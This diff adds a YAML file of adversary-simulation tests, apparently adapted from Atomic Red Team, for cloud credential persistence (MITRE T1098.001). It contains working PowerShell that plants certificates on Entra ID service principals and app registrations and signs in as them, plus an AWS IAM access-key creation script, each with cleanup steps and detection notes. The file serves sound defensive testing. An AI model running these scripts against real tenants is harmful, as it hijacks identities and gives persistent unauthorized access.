@@ -1,0 +1,227 @@
+attack_technique: T1098.001
+display_name: 'Account Manipulation: Additional Cloud Credentials'
+tactics:
+  - persistence
+  - privilege-escalation
+description: Adversaries add credentials (keys, certificates, secrets) to existing cloud users, applications and
+  service principals so they keep access with those identities' permissions, even after passwords change.
+defenses:
+  - Restricting who can manage application credentials and alerting on credential additions.
+  - Workload identity federation instead of long-lived keys, and policies that block new access keys.
+tests:
+  - id: 78b6d2b9-7a8b-4f02-87de-4eb70bea888d
+    name: Certificate credential added to an Entra ID service principal
+    description: 'Adds a self-signed certificate as a credential on an existing service principal, then signs in as
+      that service principal with it: application hijacking, which gives the attacker the service principal''s permissions.'
+    source:
+      type: art
+      art_guid: b8e747c3-bdf7-4d71-bce2-f1df2a057406
+      art_name: Azure AD Application Hijacking - Service Principal
+      changes: Uses the maintained Az module instead of ART's AzureAD module, which Microsoft has retired; the account
+        comes from SIMTEST_AZURE_USER and SIMTEST_AZURE_PASSWORD instead of inputs (ART's defaults are a made-up contoso
+        user and password); the added certificate expires after one day, as in ART; cleanup removes exactly the credential
+        the test added, by its key ID, and the certificate from the user's store; success checks the service principal
+        could sign in with the new certificate.
+    platforms:
+      - entra-id
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      target_name:
+        description: Display name of the service principal to add a credential to (a test service principal of yours).
+        type: string
+        default: SuperSP
+    dependencies:
+      - check: if ($env:SIMTEST_AZURE_USER -and $env:SIMTEST_AZURE_PASSWORD -and (Get-Module -ListAvailable Az.Resources)
+          -and (Get-Command New-SelfSignedCertificate -ErrorAction SilentlyContinue)) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Windows with the Az module installed, and SIMTEST_AZURE_USER and SIMTEST_AZURE_PASSWORD set
+    execute:
+      shell: powershell
+      command: |
+        $password = ConvertTo-SecureString -String $env:SIMTEST_AZURE_PASSWORD -AsPlainText -Force
+        $credential = New-Object System.Management.Automation.PSCredential -ArgumentList $env:SIMTEST_AZURE_USER, $password
+        Connect-AzAccount -Credential $credential -ErrorAction Stop | Out-Null
+        $o = Get-AzADServicePrincipal -DisplayName "#{target_name}" | Select-Object -First 1
+        if (-not $o) { Write-Error "service principal not found"; exit 1 }
+        $appId = $o.AppId
+        $credNotAfter = (Get-Date).AddDays(1)
+        $cert = New-SelfSignedCertificate -DnsName "simtest.example.com" -FriendlyName "SimTestCert" -CertStoreLocation Cert:\CurrentUser\My -KeyExportPolicy Exportable -Provider "Microsoft Enhanced RSA and AES Cryptographic Provider" -NotAfter (Get-Date).AddDays(2)
+        $keyValue = [System.Convert]::ToBase64String($cert.GetRawCertData())
+        $k = New-AzADSpCredential -ObjectId $o.Id -CertValue $keyValue -EndDate $credNotAfter -ErrorAction Stop
+        "$($o.Id)`n$($k.KeyId)`n$($cert.Thumbprint)" | Set-Content "$env:TEMP\simtest-T1098.001-sp.txt"
+        Write-Output "added certificate $($cert.Thumbprint) to the service principal"
+        Start-Sleep -Seconds 30
+        $tenant = (Get-AzContext).Tenant.Id
+        try { $auth = Connect-AzAccount -ServicePrincipal -Tenant $tenant -ApplicationId $appId -CertificateThumbprint $cert.Thumbprint -ErrorAction Stop } catch { Write-Error "sign-in with the added certificate failed: $_"; exit 1 }
+        Write-Output "signed in as the service principal $appId with the added certificate"
+        exit 0
+      timeout_seconds: 600
+    success_criteria: The service principal signs in with the certificate the test added.
+    cleanup:
+      shell: powershell
+      command: |
+        $f = "$env:TEMP\simtest-T1098.001-sp.txt"
+        if (Test-Path $f) {
+          $s = @(Get-Content $f)
+          $password = ConvertTo-SecureString -String $env:SIMTEST_AZURE_PASSWORD -AsPlainText -Force
+          $credential = New-Object System.Management.Automation.PSCredential -ArgumentList $env:SIMTEST_AZURE_USER, $password
+          Connect-AzAccount -Credential $credential -ErrorAction Stop | Out-Null
+        Remove-AzADSpCredential -ObjectId $s[0] -KeyId $s[1] -ErrorAction SilentlyContinue
+          $left = Get-AzADSpCredential -ObjectId $s[0] | Where-Object { $_.KeyId -eq $s[1] }
+          Get-ChildItem Cert:\CurrentUser\My | Where-Object { $_.Thumbprint -eq $s[2] } | Remove-Item -ErrorAction SilentlyContinue
+          if (-not $left -and -not (Test-Path "Cert:\CurrentUser\My\$($s[2])")) { Remove-Item $f -Force }
+        }
+      verify: if (Test-Path "$env:TEMP\simtest-T1098.001-sp.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'New credentials (certificates or secrets) added to existing applications or service principals (Entra
+        audit: Update application - Certificates and secrets management, Add service principal credentials), sign-ins
+        by those service principals soon after; AWS CreateAccessKey for a user by another identity.'
+      false_positives: Application owners rotate credentials; additions by unusual users, outside pipelines or followed
+        by immediate sign-ins are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1098/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1098.001/T1098.001.yaml
+
+  - id: f84fdea6-9c7e-4afe-8d30-1b7bb56efad4
+    name: Certificate credential added to an Entra ID app registration
+    description: Adds a self-signed certificate as a credential on an existing app registration, then signs in as
+      the application with it.
+    source:
+      type: art
+      art_guid: a12b5531-acab-4618-a470-0dafb294a87a
+      art_name: Azure AD Application Hijacking - App Registration
+      changes: Uses the maintained Az module instead of ART's AzureAD module, which Microsoft has retired; the account
+        comes from SIMTEST_AZURE_USER and SIMTEST_AZURE_PASSWORD instead of inputs (ART's defaults are a made-up contoso
+        user and password); the added certificate expires after one day, as in ART; cleanup removes exactly the credential
+        the test added, by its key ID, and the certificate from the user's store; success checks the application could
+        sign in with the new certificate.
+    platforms:
+      - entra-id
+    privilege: user
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      target_name:
+        description: Display name of the application to add a credential to (a test application of yours).
+        type: string
+        default: SuperApp
+    dependencies:
+      - check: if ($env:SIMTEST_AZURE_USER -and $env:SIMTEST_AZURE_PASSWORD -and (Get-Module -ListAvailable Az.Resources)
+          -and (Get-Command New-SelfSignedCertificate -ErrorAction SilentlyContinue)) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Windows with the Az module installed, and SIMTEST_AZURE_USER and SIMTEST_AZURE_PASSWORD set
+    execute:
+      shell: powershell
+      command: |
+        $password = ConvertTo-SecureString -String $env:SIMTEST_AZURE_PASSWORD -AsPlainText -Force
+        $credential = New-Object System.Management.Automation.PSCredential -ArgumentList $env:SIMTEST_AZURE_USER, $password
+        Connect-AzAccount -Credential $credential -ErrorAction Stop | Out-Null
+        $o = Get-AzADApplication -DisplayName "#{target_name}" | Select-Object -First 1
+        if (-not $o) { Write-Error "application not found"; exit 1 }
+        $appId = $o.AppId
+        $credNotAfter = (Get-Date).AddDays(1)
+        $cert = New-SelfSignedCertificate -DnsName "simtest.example.com" -FriendlyName "SimTestCert" -CertStoreLocation Cert:\CurrentUser\My -KeyExportPolicy Exportable -Provider "Microsoft Enhanced RSA and AES Cryptographic Provider" -NotAfter (Get-Date).AddDays(2)
+        $keyValue = [System.Convert]::ToBase64String($cert.GetRawCertData())
+        $k = New-AzADAppCredential -ObjectId $o.Id -CertValue $keyValue -EndDate $credNotAfter -ErrorAction Stop
+        "$($o.Id)`n$($k.KeyId)`n$($cert.Thumbprint)" | Set-Content "$env:TEMP\simtest-T1098.001-app.txt"
+        Write-Output "added certificate $($cert.Thumbprint) to the application"
+        Start-Sleep -Seconds 30
+        $tenant = (Get-AzContext).Tenant.Id
+        try { $auth = Connect-AzAccount -ServicePrincipal -Tenant $tenant -ApplicationId $appId -CertificateThumbprint $cert.Thumbprint -ErrorAction Stop } catch { Write-Error "sign-in with the added certificate failed: $_"; exit 1 }
+        Write-Output "signed in as the application $appId with the added certificate"
+        exit 0
+      timeout_seconds: 600
+    success_criteria: The application signs in with the certificate the test added.
+    cleanup:
+      shell: powershell
+      command: |
+        $f = "$env:TEMP\simtest-T1098.001-app.txt"
+        if (Test-Path $f) {
+          $s = @(Get-Content $f)
+          $password = ConvertTo-SecureString -String $env:SIMTEST_AZURE_PASSWORD -AsPlainText -Force
+          $credential = New-Object System.Management.Automation.PSCredential -ArgumentList $env:SIMTEST_AZURE_USER, $password
+          Connect-AzAccount -Credential $credential -ErrorAction Stop | Out-Null
+        Remove-AzADAppCredential -ObjectId $s[0] -KeyId $s[1] -ErrorAction SilentlyContinue
+          $left = Get-AzADAppCredential -ObjectId $s[0] | Where-Object { $_.KeyId -eq $s[1] }
+          Get-ChildItem Cert:\CurrentUser\My | Where-Object { $_.Thumbprint -eq $s[2] } | Remove-Item -ErrorAction SilentlyContinue
+          if (-not $left -and -not (Test-Path "Cert:\CurrentUser\My\$($s[2])")) { Remove-Item $f -Force }
+        }
+      verify: if (Test-Path "$env:TEMP\simtest-T1098.001-app.txt") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: 'New credentials (certificates or secrets) added to existing applications or service principals (Entra
+        audit: Update application - Certificates and secrets management, Add service principal credentials), sign-ins
+        by those service principals soon after; AWS CreateAccessKey for a user by another identity.'
+      false_positives: Application owners rotate credentials; additions by unusual users, outside pipelines or followed
+        by immediate sign-ins are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1098/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1098.001/T1098.001.yaml
+
+  - id: 9d0f1d55-e7b2-4bd5-b36c-26a0a1ecc1f0
+    name: Access key created for an IAM user
+    description: Creates a new access key for an existing IAM user with aws iam create-access-key, giving long-lived
+      API credentials for that user.
+    source:
+      type: art
+      art_guid: 8822c3b0-d9f9-4daf-a043-491160a31122
+      art_name: AWS - Create Access Key and Secret Key
+      changes: The new key is kept in a private file and never printed (ART saves it inside its atomics folder); ART's
+        aws_secret.sh, which rewrites lines of ~/.aws/credentials by line number and overwrites the default profile
+        when its profile is missing, is not run; skipped if the user already has two keys (the AWS limit); cleanup
+        deletes the key it created; success checks the key exists.
+    platforms:
+      - aws
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      username:
+        description: IAM user (a test user, such as the one T1136.003 creates).
+        type: string
+        default: atomicredteam
+    dependencies:
+      - check: command -v aws >/dev/null 2>&1 && aws iam get-user --user-name "#{username}" >/dev/null 2>&1 && [ "$(aws
+          iam list-access-keys --user-name "#{username}" --query "length(AccessKeyMetadata)" --output text)" -lt 2
+          ]
+        shell: sh
+        description: The AWS CLI is configured, the IAM user exists and has fewer than two access keys
+    execute:
+      shell: sh
+      command: |
+        mkdir -p "${TMPDIR:-/tmp}/simtest-T1098.001-aws" && chmod 700 "${TMPDIR:-/tmp}/simtest-T1098.001-aws"
+        aws iam create-access-key --user-name "#{username}" --query AccessKey.AccessKeyId --output text > "${TMPDIR:-/tmp}/simtest-T1098.001-aws"/key-id || exit 1
+        id=$(cat "${TMPDIR:-/tmp}/simtest-T1098.001-aws"/key-id)
+        aws iam list-access-keys --user-name "#{username}" --query "AccessKeyMetadata[].AccessKeyId" --output text | grep -q "$id" || exit 1
+        echo "access key $id created for #{username}"
+    success_criteria: The new access key is listed for the user.
+    cleanup:
+      shell: sh
+      command: |
+        if [ -s "${TMPDIR:-/tmp}/simtest-T1098.001-aws"/key-id ]; then aws iam delete-access-key --user-name "#{username}" --access-key-id "$(cat "${TMPDIR:-/tmp}/simtest-T1098.001-aws"/key-id)" && rm -rf "${TMPDIR:-/tmp}/simtest-T1098.001-aws"; else rm -rf "${TMPDIR:-/tmp}/simtest-T1098.001-aws"; fi
+      verify: '[ ! -e "${TMPDIR:-/tmp}/simtest-T1098.001-aws" ]'
+    analyst_notes:
+      triage: 'New credentials (certificates or secrets) added to existing applications or service principals (Entra
+        audit: Update application - Certificates and secrets management, Add service principal credentials), sign-ins
+        by those service principals soon after; AWS CreateAccessKey for a user by another identity.'
+      false_positives: Application owners rotate credentials; additions by unusual users, outside pipelines or followed
+        by immediate sign-ins are suspicious.
+    references:
+      - https://attack.mitre.org/techniques/T1098/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1098.001/T1098.001.yaml
